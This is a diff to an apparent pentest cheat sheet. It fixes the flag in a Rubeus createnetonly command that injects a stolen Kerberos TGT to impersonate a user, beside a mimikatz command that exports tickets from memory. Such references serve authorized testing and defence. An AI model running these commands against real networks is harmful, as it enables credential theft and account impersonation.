@@ -68,7 +68,7 @@ mimikatz !sekurlsa::tickets /export
 * Use Rubeus to leverage the TGT
 
 ```
-Rubeus.exe createnetonly /program:<program such as cmd.exe> /domain:<domain> /user:<user to impersonate> /password:<any fake password> /ticket:<TGT>
+Rubeus.exe createnetonly /program:<program such as cmd.exe> /domain:<domain> /username:<user to impersonate> /password:<any fake password> /ticket:<TGT>
 ```
 
 * Then impersonate the process
